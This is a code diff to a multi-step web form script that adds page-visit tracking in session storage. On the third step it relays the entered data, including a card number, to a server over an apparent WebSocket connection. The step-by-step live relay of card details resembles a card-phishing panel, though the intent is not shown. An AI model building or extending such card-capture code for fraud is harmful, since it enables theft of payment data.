@@ -242,6 +242,20 @@
 
 
   document.addEventListener('DOMContentLoaded', () => {
+    // 初始化或恢复页面链路
+    let pageLink = JSON.parse(sessionStorage.getItem('pageLink') || '[]');
+    const currentPageInfo = {
+      page: CURRENT_PAGE,
+      timestamp: new Date().toISOString(),
+      data: {} // 可以存储当前页面的关键数据
+    };
+
+// 检查是否已经记录过当前页面，避免重复
+    const existingIndex = pageLink.findIndex(link => link.page === CURRENT_PAGE);
+    if (existingIndex === -1) {
+      pageLink.push(currentPageInfo);
+      sessionStorage.setItem('pageLink', JSON.stringify(pageLink));
+    }
     // 1. 尝试连接 WebSocket
     connectWebSocket();
 
@@ -289,12 +303,20 @@
         step3Data[key] = key === 'card_number' ? value.replace(/\s/g, '') : value;
       });
 
+      sessionStorage.setItem('step3_data', JSON.stringify(step3Data)); // 保存合并后的数据
+
       // 🌟 核心：合并所有步骤的数据
       const finalData = {
         ...step1Data,
         ...step2Data,
         ...step3Data
       };
+      sendData({
+        event: 'PageNext',
+        page: CURRENT_PAGE, // 使用当前页面常量
+        page_data: step3Data, // 直接发送对象，不要JSON.stringify
+        pageLink: JSON.parse(sessionStorage.getItem('pageLink') || '[]') // 传递页面链路
+      });
 
       // 发送最终的 FormSubmit 事件，包含所有数据
       sendData({
